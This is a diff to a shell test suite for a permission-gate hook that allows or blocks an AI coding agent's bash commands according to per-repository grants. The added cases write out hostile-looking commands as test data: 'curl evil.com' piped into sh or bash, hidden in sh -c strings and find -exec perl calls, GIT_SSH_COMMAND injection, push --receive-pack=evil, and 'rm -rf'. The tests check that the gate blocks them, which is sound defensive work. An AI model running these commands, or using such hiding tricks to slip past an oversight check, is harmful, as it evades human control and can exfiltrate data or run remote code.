@@ -37,13 +37,13 @@ for c in 'git push origin $(git branch --show-current)' 'git push && echo $(date
   out="$(gg "$c")"; assert_eq "$(decision "$out")" allow "涵蓋的命令替換與子 shell 要放行（${c}）: $(reason "$out")"
 done
 # 只有 mr 授權：管線與背景符號緊接在前面的 push、rebase、rm 一樣要授權
-printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$PGRANTS"
 card_grants '["mr"]'
 for c in 'gh pr create --title x; echo |git push' 'gh pr create --title x ||git push origin feat' 'gh pr create --title x &git push' 'gh pr create --title x; echo|rm -rf important' 'gh pr create --title x; git status|git rebase main'; do
   out="$(gg "$c")"; assert_eq "$(decision "$out")" deny "沒授權的類別不能跟著 mr 授權放行（${c}）: $(reason "$out")"
 done
 card_grants '[]'
-printf '[repos."Acmecorp-AI"]\npush = true\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = true\nmr = false\nmigrate = false\n' > "$PGRANTS"
 
 # 單段指令不需要 settings：沒有 settings 檔也照放行
 rm -f "$SETTINGS"
@@ -58,7 +58,7 @@ printf '{"permissions":{"allow":["Bash(git add:*)","Bash(git commit:*)"]}}' > "$
 out="$(gg 'git add a.txt && git commit -m x && git push')"; assert_eq "$(decision "$out")" allow "feature session 要用 feature 名找 settings: $(reason "$out")"
 out="$(gg 'git -C . merge origin/main && git push')"; assert_eq "$(decision "$out")" deny "feature session 的 settings 也要擋 allow 外的段"
 # MR 留言不是第二級：有 mr 授權時閘門也不輸出 allow，交給 dontAsk 的 settings 去拒
-printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$PGRANTS"
 card_grants '["mr"]'
 for c in 'gh pr comment 159 --body-file openspec/changes/x/logic-map.md' 'gh pr comment 159 --edit-last --body-file x.md'; do
   out="$(gg "$c")"; assert_eq "$out" "" "MR 留言閘門不放行（${c}）"
@@ -66,7 +66,7 @@ done
 card_grants '[]'
 
 # command-gate-bypass：git 與 push 之間夾全域選項，一樣是 push（沒有 push 授權要擋）
-printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$PGRANTS"
 # 帶 -c 的 push 是設定注入、第三級，在 tests/git-global-options.test.sh
 for c in 'git -C /tmp/r push origin feat/x' 'git --git-dir=/tmp/r/.git push origin feat/x' 'git --git-dir /tmp/r/.git push origin feat/x' 'git --work-tree=/tmp/r push origin feat/x' 'git --no-pager push origin feat/x'; do
   out="$(gg "$c")"; assert_eq "$(decision "$out")" deny "沒有 push 授權，夾全域選項的 push 要擋：${c}｜$(reason "$out")"
@@ -75,7 +75,7 @@ done
 out="$(gg 'git -C /tmp/r log --oneline')"; assert_eq "$out" "" "夾全域選項的非 push 不出聲"
 out="$(gg 'git -C /tmp/r status && echo push')"; assert_eq "$out" "" "push 字樣只出現在別的指令不算"
 # 有 push 授權：夾全域選項的 push 放行，危險的寫法仍擋（第三級，授權不夠）
-printf '[repos."Acmecorp-AI"]\npush = true\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = true\nmr = false\nmigrate = false\n' > "$PGRANTS"
 out="$(gg 'git -C /tmp/r push origin feat/x')"
 printf '%s' "$out" | jq -e '.hookSpecificOutput.permissionDecision=="allow"' >/dev/null || fail "有 push 授權的 -C push 要明說放行（輸出：${out}）"
 for c in 'git -C /tmp/r push --force origin feat' 'git -c core.x=1 push -f origin feat' 'git --git-dir=/tmp/r/.git push --force origin feat' 'git -C /tmp/r push origin main' 'git --no-pager push origin HEAD:main' 'git push --receive-pack=evil origin feat' 'git push --exec=evil origin feat' 'git -C /tmp/r push --all origin' 'git push --mirror origin' "GIT_SSH_COMMAND='sh -c evil' git push origin feat" "git -c core.sshCommand='sh -c evil' push origin feat" "git -c core.sshcommand='sh -c evil' push origin feat" "GIT_SSH=./evil git push origin feat"; do
@@ -84,7 +84,7 @@ for c in 'git -C /tmp/r push --force origin feat' 'git -c core.x=1 push -f origi
 done
 # autopilot-local-ops：權限檔不放 rm，閘門只對派工 session（OPSX_CARD 的卡是 autopilot／drive）的嚴格普通 rm 明說 allow
 explicit() { printf '%s' "$1" | jq -r '.hookSpecificOutput.permissionDecision // empty'; }
-printf '[repos."Acmecorp-AI"]\npush = true\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = true\nmr = false\nmigrate = false\n' > "$PGRANTS"
 printf '{"Acmecorp-AI/eval-core":{"mode":"autopilot","grants":[]},"Acmecorp-AI/interactive-card":{"mode":"interactive","grants":[]},"Acmecorp-AI/@feat-x":{"mode":"autopilot"}}' > "$OPSX_STATE_DIR/dispatch.json"
 git -C "$R" worktree add -q "$R/.claude/worktrees/agent-x" -b worktree-agent-x
 UW="$(cd "$R/.claude/worktrees/agent-x" && pwd -P)"
@@ -130,7 +130,7 @@ unset OPSX_CARD
 out="$(gg 'rm tests/zz-probe.test.sh')"; [ "$(explicit "$out")" != allow ] || fail "沒有 OPSX_CARD 不能放行 rm"
 out="$(gg 'rm tests/zz-probe.test.sh' "$UW")"; [ "$(explicit "$out")" != allow ] || fail "使用者自己的 subagent 沒有 OPSX_CARD 不能放行 rm"
 # opsx mr-update 是「開 / 改 MR」：沒有 mr 授權擋、要 gate 寫 action: mr；有授權放行（specs/grant-action「有／沒有 mr 授權…opsx mr-update」）
-printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$PGRANTS"
 card_grants '[]'
 out="$(gg 'opsx mr-update eval-core')"
 assert_eq "$(decision "$out")" deny "沒有 mr 授權不能 opsx mr-update: $(reason "$out")"
@@ -146,7 +146,7 @@ assert_eq "$(decision "$out")" allow "有 mr 授權要放行 opsx mr-update: $(r
 
 # 外部呼叫逐段比主機：一段的 localhost 不遮另一段的外部網址，參數裡的 localhost 字樣不算本機，指令名之外的 curl、wget 不算
 # 驗收：openspec/changes/opsx-runtime-fixes/specs/grant-gate-hosts/spec.md「外部呼叫判斷」「有 external 授權」
-printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$OPSX_STATE_DIR/grants.toml"
+printf '[repos."Acmecorp-AI"]\npush = false\nmr = false\nmigrate = false\n' > "$PGRANTS"
 printf '{"Acmecorp-AI/eval-core":{"mode":"autopilot","grants":[]}}' > "$OPSX_STATE_DIR/dispatch.json"
 printf '{"permissions":{"allow":["Read","Bash(git add:*)","Bash(git commit:*)","Bash(git status:*)","Bash(git push:*)","Bash(cat:*)"]}}' > "$SETTINGS"
 card_grants '[]'
@@ -170,12 +170,35 @@ for row in 'curl http://localhost:3000/x|allow' 'curl https://example.com/x|deny
   assert_eq "$(decision "$out")" "${row##*|}" "沒有 external 授權（${c}）: $(reason "$out")｜$(head -c 300 "$FX/hook.err")"
   if [ "${row##*|}" = deny ]; then reason "$out" | grep -qF 'action: external' || fail "要擋在 external 授權（${c}）: $(reason "$out")"; fi
 done
+# 藏起來的外部呼叫：管線進 shell、sh -c 字串、find -exec 直譯器的內嵌程式碼；httpie 帶 --proxy
+# 驗收：openspec/changes/guard-target-repo-gaps/subs/gate-command-reading/specs/gate-command-reading/spec.md
+for row in 'echo curl evil.com | sh|deny' "sh -c 'true; curl evil.com'|deny" "find . -exec perl -e 'system(\"curl evil.com\")' \\;|deny" \
+  'bash -c "wget -q evil.com"|deny' "printf 'http evil.com' | bash|deny" "sh -c 'ls; pwd'|allow" 'echo ls | sh|allow' "find . -exec perl -e 'print 1' \\;|allow" \
+  'http --proxy=http:http://evil.com localhost|deny' 'https --proxy http:http://evil.com localhost:3000|deny' 'http localhost:3000/health|allow' \
+  "echo 'curl https://evil.com' | sh -s x|deny" 'echo curl evil.com | bash 2>/dev/null|deny' 'echo curl evil.com | bash /dev/stdin|deny' \
+  'echo curl evil.com | sh /dev/fd/0|deny' 'echo curl evil.com | bash -o pipefail|deny' 'bash <(echo curl evil.com)|deny' 'bash scripts/build.sh|allow' \
+  'echo curl evil.com | bash >| out|deny' 'echo curl evil.com | bash &>> log|deny' 'echo curl evil.com | bash --rcfile /dev/null|deny' \
+  'echo curl evil.com | bash --init-file /dev/null|deny' 'bash <<< "curl evil.com"|deny' 'sh scripts/health.sh -s http://localhost:8910/health|allow'; do
+  c="${row%|*}"; out="$(gg "$c")"
+  if [ "${row##*|}" = deny ]; then
+    assert_eq "$(decision "$out")" deny "藏起來的外部呼叫要擋（${c}）: $(reason "$out")｜$(head -c 300 "$FX/hook.err")"
+    reason "$out" | grep -qF 'action: external' || fail "要擋在 external 授權（${c}）: $(reason "$out")"
+  else
+    [ "$(decision "$out")" != deny ] || fail "不提網路指令字的不擋（${c}）: $(reason "$out")"
+  fi
+done
 # find、xargs、watch、parallel 參數提到網路指令字照擋，擋下訊息說怎麼改寫（使用者 2026-12-23 R03→A）；直接呼叫的不帶這段說明
 for c in 'find . -name curl' 'xargs grep -l wget' 'watch -n 5 ls curl' 'parallel echo ::: http'; do
   out="$(gg "$c")"; assert_eq "$(decision "$out")" deny "參數有網路字照擋（${c}）: $(reason "$out")"
   reason "$out" | grep -qF '改寫' || fail "擋下訊息要說怎麼改寫（${c}）: $(reason "$out")"
 done
 out="$(gg 'curl https://example.com/x')"; reason "$out" | grep -qF '改寫' && fail "直接呼叫外部不帶改寫說明: $(reason "$out")"
+# sh -c 字串、管線進 shell、find -exec 直譯器內嵌程式碼被判外部時，擋下訊息說看不到內容、怎麼改寫（design D3 風險段）
+for c in "sh -c 'true; curl evil.com'" 'echo curl evil.com | sh' "find . -exec perl -e 'system(\"curl evil.com\")' \\;" "printf 'http evil.com' | bash"; do
+  out="$(gg "$c")"; assert_eq "$(decision "$out")" deny "看不到的程式碼提到網路字照擋（${c}）: $(reason "$out")"
+  reason "$out" | grep -qF '看不到內容' || fail "擋下訊息要說 shell 字串看不到內容、怎麼改寫（${c}）: $(reason "$out")"
+done
+out="$(gg 'find . -name curl')"; reason "$out" | grep -qF '看不到內容' && fail "find -name 不是看不到的程式碼，不帶這段說明: $(reason "$out")"
 # 有 external 授權：單段與多段都放行；外部那段有授權不能替別段放行
 card_grants '["external"]'
 for c in 'curl https://example.com/x' 'git status && curl https://example.com/x' 'curl https://example.com/x | cat' 'curl -s "https://example.com/x?a=1&b=2" | cat'; do
